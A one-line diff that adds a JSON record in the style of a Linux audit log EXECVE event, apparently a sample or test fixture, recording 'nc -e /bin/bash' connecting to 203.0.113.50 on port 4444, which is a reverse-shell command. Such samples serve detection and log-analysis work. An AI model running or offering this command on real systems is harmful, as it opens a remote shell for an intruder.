@@ -1,0 +1,1 @@
+{"type": "EXECVE", "comm": "nc", "a0": "nc", "a1": "-e", "a2": "/bin/bash", "a3": "203.0.113.50 4444", "key": "exec"}
